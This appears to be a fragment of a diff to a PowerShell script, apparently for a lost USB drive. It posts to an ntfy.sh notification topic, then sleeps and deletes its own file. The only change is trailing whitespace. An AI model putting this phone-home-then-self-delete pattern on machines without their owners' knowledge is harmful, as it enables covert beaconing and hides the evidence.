@@ -30,4 +30,4 @@ Invoke-RestMethod "https://ntfy.sh/Lost_usb_windows" `
 
 # self-delete after a delay
 Start-Sleep 15
-Remove-Item $MyInvocation.MyCommand.Path -Force -ErrorAction SilentlyContinue
+Remove-Item $MyInvocation.MyCommand.Path -Force -ErrorAction SilentlyContinue  
